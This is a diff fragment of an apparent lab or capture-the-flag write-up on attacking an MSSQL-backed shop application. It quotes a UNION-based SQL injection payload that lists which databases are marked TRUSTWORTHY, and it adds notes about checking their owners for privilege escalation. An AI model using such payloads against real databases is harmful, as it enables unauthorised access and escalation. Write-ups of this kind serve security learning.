@@ -275,4 +275,8 @@ This shows me i am `TRUSTWORTHY` on both `GearVaultShop` and `msdb`
 ' UNION SELECT '1',(SELECT name+':'+CAST(is_trustworthy_on AS VARCHAR(1))+',' FROM sys.databases FOR XML PATH('')),'3','4','5','6' -- -
 ```
 
+![](Pasted%20image%2020261203191843.png)
 
+Ill then check the roles and get the owner of those databases i am trustworthy on
+
+Both are owner
